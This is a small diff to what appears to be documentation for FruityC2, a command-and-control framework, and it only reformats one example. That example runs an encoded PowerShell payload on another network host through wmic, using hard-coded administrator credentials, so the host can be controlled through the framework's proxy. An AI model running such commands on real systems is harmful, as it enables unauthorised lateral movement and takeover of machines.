@@ -57,7 +57,8 @@ As part of FruityC2 interface, we have now a powershell encoder that can be used
 I know that I’m able to use wmic to execute commands on a server in the network, and I want to control and route this server through FruityC2 Proxy. 
 
 Command example:
-shell wmic /node:172.16.45.175 /user:administrator /password:x.123456 process call create "cmd.exe /c powershell -e SQBFAF…
+<br>
+`shell wmic /node:172.16.45.175 /user:administrator /password:x.123456 process call create "cmd.exe /c powershell -e SQBFAF…`
 
 <img src="http://i.imgur.com/8NeURu1.png" w-idth="760">
 
